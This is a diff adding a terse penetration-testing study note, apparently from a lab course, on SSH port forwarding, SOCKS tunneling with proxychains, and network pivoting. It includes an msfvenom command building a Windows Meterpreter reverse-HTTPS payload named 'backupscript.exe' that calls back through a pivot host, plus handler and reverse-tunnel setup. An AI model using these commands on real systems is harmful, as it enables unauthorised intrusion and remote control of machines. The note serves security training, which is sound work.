@@ -1,0 +1,93 @@
+---
+id: 5ecd26bc-d156-453f-86e8-1a084e86f5c6
+created: 2026-07-24T18:54:17
+---
+
+# Dynamic Port Fwding w SSH & SOCKS Tunneling
+
+## Port Fwding
+- redirect communication request from 1 port to another
+- TCP = primary communcation layer to provide interacting
+- different application layer protocols (SSH) or non application layer protocols (SOCKS) can be used to encapsulate fwded traffic
+- effective in bypassing firewalls & using existing srvs on host to pivot to other networks
+
+### SSH Local Port Fwding
+
+#### Executing Local Port Fwd
+- `ssh -L 1234:localhost:3306 ubuntu@10.129.202.64`
+
+#### Confirm Port Fwd (Netstat)
+- `netstat -antp | grep 1234`
+
+#### Confirm Port Fwd (NMAP)
+- `nmap -v -sV -p1234 localhost`
+
+## Setting up to Pivot
+- check NICs (`ifconfig`)
+- dont know where srv lies on other side of netw -> scan smaller range of IPs (1-200) or entire subnet (.0/23)
+```bash
+ubuntu@WEB01:~$ ifconfig 
+
+ens192: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 1500
+        inet 10.129.202.64  netmask 255.255.0.0  broadcast 10.129.255.255
+        inet6 dead:beef::250:56ff:feb9:52eb  prefixlen 64  scopeid 0x0<global>
+        inet6 fe80::250:56ff:feb9:52eb  prefixlen 64  scopeid 0x20<link>
+        ether 00:50:56:b9:52:eb  txqueuelen 1000  (Ethernet)
+        RX packets 35571  bytes 177919049 (177.9 MB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 10452  bytes 1474767 (1.4 MB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+
+ens224: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 1500
+        inet 172.16.5.129  netmask 255.255.254.0  broadcast 172.16.5.255
+        inet6 fe80::250:56ff:feb9:a9aa  prefixlen 64  scopeid 0x20<link>
+        ether 00:50:56:b9:a9:aa  txqueuelen 1000  (Ethernet)
+        RX packets 8251  bytes 1125190 (1.1 MB)
+        RX errors 0  dropped 40  overruns 0  frame 0
+        TX packets 1538  bytes 123584 (123.5 KB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+
+lo: flags=73<UP,LOOPBACK,RUNNING>  mtu 65536
+        inet 127.0.0.1  netmask 255.0.0.0
+        inet6 ::1  prefixlen 128  scopeid 0x10<host>
+        loop  txqueuelen 1000  (Local Loopback)
+        RX packets 270  bytes 22432 (22.4 KB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 270  bytes 22432 (22.4 KB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+```
+- can't perform through attack host (doesn't route to /23)
+- need `dynamic port fwd` & pivot network packets via ubuntu server
+- done by starting SOCKS listener on localhost, config SSH to fwd traffic to network
+- = `SSH Tunneling` over `SOCKS proxy` (**socket secure**)
+
+### Enabling Dynamic Port Fwding w SSH
+- `ssh -D 9050 ubuntu@<ip>`
+- `-D` -> enable dynamic port fwd
+- `proxychains` to route any tool's packets over port `9050`
+  - `/etc/proxychains.conf` -> `socks4 127.0.0.1 9050`
+
+### Nmap w Proxychains (SOCKS Tunneling)
+- `proxychains nmap -v -sn 172.16.5.1-200`
+- can only perform **full TCP Connect scan**
+
+### Enumerating win target w Proxychains
+- `proxychains nmap -v -Pn -sT <ip>`
+
+## Metasploit w ProxyChains
+- `proxychains msfconsole`
+
+# Remote/Reverse Port Fwding w SSH
+- fwd local srv to remote port
+- need to find pivot host (common connection point b/w attack host & target)
+
+## Msfvenom payload
+- create Meterpreter HTTPS payload
+- use pivot IP for payload rev connection
+- `msfvenom -p windows/x86/meterpreter/reverse_https lhost=<IPofPivot> -f exe -o backupscript.exe LPORT=8080`
+
+## Configuring & Starting multi/handler
+- `exploit/multi/handler`
+- `payload windows x64.meterpreter/reverse_https`
+- transfer payload to pivot, then to windows target
+- `ssh -R <internal IP of PivotHost>:8080:0.0.0.0:8000 ubuntu@<targetIP> -vN`
